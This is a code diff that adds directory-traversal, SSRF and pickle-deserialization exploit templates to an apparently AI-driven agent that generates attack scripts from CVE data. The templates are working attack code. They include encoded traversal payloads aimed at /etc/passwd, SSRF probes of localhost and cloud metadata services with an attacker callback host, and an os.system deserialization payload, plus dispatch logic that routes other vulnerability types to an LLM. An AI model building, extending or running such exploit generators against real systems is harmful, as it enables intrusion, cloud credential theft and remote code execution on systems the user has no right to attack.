@@ -164,6 +164,205 @@ if __name__ == "__main__":
     exploit()
 """
 
+    DIRECTORY_TRAVERSAL = """#!/usr/bin/env python3
+\"\"\"
+Directory Traversal Exploit for {cve_id}
+
+Target: {target_url}
+Vulnerability: {description}
+\"\"\"
+
+import requests
+import sys
+
+TARGET_URL = "{target_url}"
+TARGET_FILE = "{target_file}"
+
+def exploit():
+    \"\"\"Execute directory traversal attack.\"\"\"
+    # Directory traversal payloads
+    payloads = [
+        f"../../../{{TARGET_FILE}}",
+        f"....//....//....//{{TARGET_FILE}}",
+        f"..%2f..%2f..%2f{{TARGET_FILE}}",
+        f"..%252f..%252f..%252f{{TARGET_FILE}}",
+    ]
+
+    print(f"[*] Targeting: {{TARGET_URL}}")
+    print(f"[*] Attempting to read: {{TARGET_FILE}}")
+
+    for i, payload in enumerate(payloads, 1):
+        print(f"\\n[*] Payload {{i}}/{{len(payloads)}}: {{payload}}")
+
+        try:
+            # Test with GET parameter
+            response = requests.get(
+                TARGET_URL,
+                params={{"{param}": payload}},
+                timeout=10
+            )
+
+            print(f"[*] Status Code: {{response.status_code}}")
+
+            # Check for successful file read
+            if response.status_code == 200 and len(response.text) > 0:
+                # Look for file content indicators
+                if any(indicator in response.text.lower() for indicator in ["root:", "etc/", "usr/", "[extensions]"]):
+                    print("[+] DIRECTORY TRAVERSAL SUCCESSFUL!")
+                    print(f"[+] File content (first 200 chars):\\n{{response.text[:200]}}")
+                    return True
+
+        except Exception as e:
+            print(f"[-] Payload {{i}} failed: {{e}}")
+
+    print("[-] All payloads failed")
+    return False
+
+if __name__ == "__main__":
+    success = exploit()
+    sys.exit(0 if success else 1)
+"""
+
+    SSRF = """#!/usr/bin/env python3
+\"\"\"
+Server-Side Request Forgery (SSRF) Exploit for {cve_id}
+
+Target: {target_url}
+Vulnerability: {description}
+\"\"\"
+
+import requests
+import sys
+import time
+
+TARGET_URL = "{target_url}"
+CALLBACK_URL = "{callback_url}"
+
+def exploit():
+    \"\"\"Execute SSRF attack.\"\"\"
+    # SSRF payloads targeting internal services
+    payloads = [
+        "http://localhost/admin",
+        "http://127.0.0.1:8080/",
+        "http://169.254.169.254/latest/meta-data/",  # AWS metadata
+        "http://metadata.google.internal/",  # GCP metadata
+        "file:///etc/passwd",
+        CALLBACK_URL if CALLBACK_URL else "http://attacker.com/callback",
+    ]
+
+    print(f"[*] Targeting: {{TARGET_URL}}")
+    print(f"[*] Testing SSRF payloads...")
+
+    for i, payload in enumerate(payloads, 1):
+        print(f"\\n[*] Payload {{i}}/{{len(payloads)}}: {{payload}}")
+
+        try:
+            response = requests.post(
+                TARGET_URL,
+                data={{"{param}": payload}},
+                json={{"{param}": payload}},
+                timeout=10
+            )
+
+            print(f"[*] Status Code: {{response.status_code}}")
+            print(f"[*] Response length: {{len(response.text)}}")
+
+            # Check for SSRF success indicators
+            if response.status_code == 200:
+                content = response.text.lower()
+
+                # Check for internal service responses
+                if any(indicator in content for indicator in [
+                    "root:",
+                    "ami-id",
+                    "instance-id",
+                    "metadata",
+                    "internal",
+                    "localhost",
+                ]):
+                    print("[+] SSRF SUCCESSFUL!")
+                    print(f"[+] Response (first 300 chars):\\n{{response.text[:300]}}")
+                    return True
+
+        except requests.exceptions.Timeout:
+            print("[!] Request timed out - possible SSRF to slow service")
+        except Exception as e:
+            print(f"[-] Payload {{i}} error: {{e}}")
+
+    print("[-] No clear SSRF success detected")
+    return False
+
+if __name__ == "__main__":
+    success = exploit()
+    sys.exit(0 if success else 1)
+"""
+
+    DESERIALIZATION = """#!/usr/bin/env python3
+\"\"\"
+Deserialization Exploit for {cve_id}
+
+Target: {target_url}
+Vulnerability: {description}
+\"\"\"
+
+import requests
+import sys
+import base64
+import pickle
+
+TARGET_URL = "{target_url}"
+
+def exploit():
+    \"\"\"Execute deserialization attack.\"\"\"
+    print(f"[*] Targeting: {{TARGET_URL}}")
+    print(f"[*] Creating malicious serialized payload...")
+
+    # Create a simple payload that executes a command
+    class ExploitPayload:
+        def __reduce__(self):
+            import os
+            # Safe command for testing
+            return (os.system, ('echo "DESERIALIZATION SUCCESSFUL"',))
+
+    try:
+        # Serialize the payload
+        serialized = pickle.dumps(ExploitPayload())
+        payload_b64 = base64.b64encode(serialized).decode()
+
+        print(f"[*] Payload size: {{len(payload_b64)}} bytes")
+
+        # Send payload
+        response = requests.post(
+            TARGET_URL,
+            data={{"{param}": payload_b64}},
+            cookies={{"{param}": payload_b64}},
+            headers={{"X-Serialized-Data": payload_b64}},
+            timeout=10
+        )
+
+        print(f"[*] Status Code: {{response.status_code}}")
+        print(f"[*] Response:\\n{{response.text[:500]}}")
+
+        # Check for successful deserialization
+        if "DESERIALIZATION SUCCESSFUL" in response.text:
+            print("[+] DESERIALIZATION ATTACK SUCCESSFUL!")
+            return True
+        elif response.status_code == 500:
+            print("[!] Server error - payload may have executed")
+            return True
+        else:
+            print("[-] Attack status unclear")
+            return False
+
+    except Exception as e:
+        print(f"[-] Error: {{e}}")
+        return False
+
+if __name__ == "__main__":
+    success = exploit()
+    sys.exit(0 if success else 1)
+"""
+
 
 class GeneratorAgent(BaseAgent):
     """
@@ -307,6 +506,12 @@ class GeneratorAgent(BaseAgent):
                 exploit = self._generate_xss_exploit(cve_id, analysis, target_url)
             elif "rce" in vuln_type or "remote code execution" in vuln_type:
                 exploit = self._generate_rce_exploit(cve_id, analysis, target_url)
+            elif "directory traversal" in vuln_type or "path traversal" in vuln_type:
+                exploit = self._generate_directory_traversal_exploit(cve_id, analysis, target_url)
+            elif "ssrf" in vuln_type or "server-side request forgery" in vuln_type:
+                exploit = self._generate_ssrf_exploit(cve_id, analysis, target_url)
+            elif "deserialization" in vuln_type or "unsafe deserialization" in vuln_type:
+                exploit = self._generate_deserialization_exploit(cve_id, analysis, target_url)
             else:
                 # Use LLM for other types
                 exploit = await self._generate_with_llm(cve_id, analysis, target_url)
@@ -456,6 +661,88 @@ class GeneratorAgent(BaseAgent):
             "usage": "python exploit.py",
             "dependencies": ["requests"],
             "notes": "Modify COMMAND to execute different commands",
+        }
+
+    def _generate_directory_traversal_exploit(
+        self,
+        cve_id: str,
+        analysis: dict,
+        target_url: str,
+    ) -> dict:
+        """Generate directory traversal exploit from template."""
+        description = analysis.get("exploit_strategy", "Directory Traversal")
+        target_file = "etc/passwd"  # Common target
+        param = "file"  # Common parameter name
+
+        code = ExploitTemplate.DIRECTORY_TRAVERSAL.format(
+            cve_id=cve_id,
+            target_url=target_url,
+            description=description,
+            target_file=target_file,
+            param=param,
+        )
+
+        return {
+            "code": code,
+            "language": "python",
+            "type": "directory_traversal",
+            "usage": "python exploit.py",
+            "dependencies": ["requests"],
+            "notes": "Modify TARGET_FILE to read different files",
+        }
+
+    def _generate_ssrf_exploit(
+        self,
+        cve_id: str,
+        analysis: dict,
+        target_url: str,
+    ) -> dict:
+        """Generate SSRF exploit from template."""
+        description = analysis.get("exploit_strategy", "Server-Side Request Forgery")
+        callback_url = "http://attacker.example.com/callback"  # Placeholder
+        param = "url"  # Common parameter name
+
+        code = ExploitTemplate.SSRF.format(
+            cve_id=cve_id,
+            target_url=target_url,
+            description=description,
+            callback_url=callback_url,
+            param=param,
+        )
+
+        return {
+            "code": code,
+            "language": "python",
+            "type": "ssrf",
+            "usage": "python exploit.py",
+            "dependencies": ["requests"],
+            "notes": "Modify CALLBACK_URL for external verification",
+        }
+
+    def _generate_deserialization_exploit(
+        self,
+        cve_id: str,
+        analysis: dict,
+        target_url: str,
+    ) -> dict:
+        """Generate deserialization exploit from template."""
+        description = analysis.get("exploit_strategy", "Unsafe Deserialization")
+        param = "data"  # Common parameter name
+
+        code = ExploitTemplate.DESERIALIZATION.format(
+            cve_id=cve_id,
+            target_url=target_url,
+            description=description,
+            param=param,
+        )
+
+        return {
+            "code": code,
+            "language": "python",
+            "type": "deserialization",
+            "usage": "python exploit.py",
+            "dependencies": ["requests"],
+            "notes": "Payload uses pickle serialization - modify for other formats",
         }
 
     async def _generate_with_llm(
